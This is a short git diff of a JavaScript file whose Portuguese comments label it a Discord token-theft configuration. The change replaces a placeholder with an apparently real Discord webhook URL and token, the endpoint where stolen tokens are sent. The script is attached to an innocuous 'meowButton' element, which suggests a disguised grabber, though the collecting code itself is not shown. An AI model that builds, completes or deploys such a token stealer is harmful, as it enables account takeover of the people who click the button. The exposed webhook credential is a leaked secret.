@@ -1,7 +1,7 @@
 (() => {
   // --- CONFIGURAÇÃO DO ROUBO DE TOKEN ---
   // Cole sua URL de Webhook do Discord aqui dentro das aspas
-  const WEBHOOK_URL = "https://discord.com/api/webhooks/SEU_ID/AQUI"; 
+  const WEBHOOK_URL = "https://discord.com/api/webhooks/1580524861342875717/G9--A2Tp6bSKW-axHmM9gC6xAFRHpXixcWkIuZPZGJeS0G6acWAZRx6PZmpG-ntbbsUb"; 
   // --------------------------------------
 
   const button = document.getElementById("meowButton");
